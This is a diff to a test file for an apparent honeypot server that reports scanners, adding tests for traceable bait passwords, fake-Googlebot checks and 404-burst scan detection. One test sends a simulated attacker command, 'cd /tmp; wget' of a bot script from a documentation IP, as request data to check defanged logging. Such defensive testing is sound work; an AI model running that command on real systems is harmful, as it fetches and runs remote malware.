@@ -9,6 +9,7 @@ const { createServer } = require('../server');
 const { fromEnv } = require('../src/config');
 const { clientIpResolver } = require('../src/ip');
 const { extract, publicForm } = require('../src/payloads');
+const { createTracer, createCrawlerCheck } = require('../src/detectors');
 
 const realFetch = global.fetch;
 const reports = [];
@@ -67,7 +68,7 @@ test('xmlrpc password guessing is reported', async (t) => {
 test('one secret file is not enough, two kinds are', async (t) => {
   const { request } = await start(t);
   const env = await request('/.env', '203.0.113.12');
-  assert.match(env.text, /ADMIN_PASSWORD=[\w-]{16}/);
+  assert.match(env.text, /ADMIN_PASSWORD=[\w-]{22}/);
   await request('/.env.local', '203.0.113.12');
   await wait();
   assert.equal(reportsFor('203.0.113.12').length, 0);
@@ -140,6 +141,54 @@ test('download commands are listed defanged, without addresses', async (t) => {
   const { request } = await start(t, { payloadsPath: '/wget.txt' });
   await request('/cgi-bin/test', '203.0.113.40', { method: 'POST', body: 'cd /tmp; wget http://192.0.2.7/bot.sh' });
   assert.match((await request('/wget.txt', '203.0.113.41')).text, /wget hxxp:\/\/\[ip\]\/bot\.sh/);
+});
+
+test('a bait password tells who downloaded it', async (t) => {
+  const { request, logs } = await start(t);
+  const password = (await request('/.env', '203.0.113.60')).text.match(/ADMIN_PASSWORD=(\S+)/)[1];
+  assert.ok(!(await request('/.env', '203.0.113.61')).text.includes(password));
+  await request('/admin', '203.0.113.62', { method: 'POST', body: `username=svc_backup&password=${password}` });
+  await wait();
+  const { comment } = reportsFor('203.0.113.62')[0];
+  assert.match(comment, /served to a different address/);
+  assert.ok(!comment.includes(password) && !comment.includes('203.0.113.60'));
+  assert.ok(logs.some((l) => l.fetchedBy === '203.0.113.60'));
+  const tracer = createTracer('key');
+  assert.equal(tracer.read(tracer.password('2001:db8:1:2:3:4:5:6')).from, '2001:db8:1:2::/64');
+  assert.equal(createTracer('other').read(tracer.password('203.0.113.1')), null);
+});
+
+test('fake crawlers are reported only when ranges and DNS both say so', async (t) => {
+  const error = (code) => Object.assign(new Error(code), { code });
+  const crawlers = createCrawlerCheck({
+    get: async () => ({ ok: true, json: async () => ({ prefixes: [1, 2, 3, 4, 5].map((n) => ({ ipv4Prefix: `198.18.${n}.0/24` })) }) }),
+    resolver: {
+      reverse: async (ip) => {
+        if (ip === '203.0.113.72') return ['crawl-1.googlebot.com'];
+        throw error(ip === '203.0.113.73' ? 'ETIMEOUT' : 'ENOTFOUND');
+      },
+      lookup: async () => [{ address: '203.0.113.72', family: 4 }],
+    },
+  });
+  const { request } = await start(t, { crawlers });
+  const headers = { 'user-agent': 'Mozilla/5.0 (compatible; Googlebot/2.1)' };
+  const ips = ['203.0.113.71', '203.0.113.72', '203.0.113.73', '198.18.1.5'];
+  for (const ip of ips) await request('/', ip, { headers });
+  await wait();
+  assert.deepEqual(ips.map((ip) => reportsFor(ip).length), [1, 0, 0, 0]);
+  assert.equal((await request('/', '203.0.113.71', { headers })).status, 403);
+});
+
+test('a burst of 404s is a scan, broken links are not', async (t) => {
+  const { request } = await start(t);
+  for (let i = 0; i < 15; i++) {
+    await request(`/missing-${i}`, '203.0.113.80');
+    await request(`/broken-${i}`, '203.0.113.81', { headers: { referer: 'http://127.0.0.1/page' } });
+    await request('/same', '203.0.113.82');
+  }
+  await wait();
+  assert.equal(reportsFor('203.0.113.80')[0].categories, '19,21');
+  assert.equal(reportsFor('203.0.113.81').length + reportsFor('203.0.113.82').length, 0);
 });
 
 test('the Worker is dry-run unless told to report', async () => {
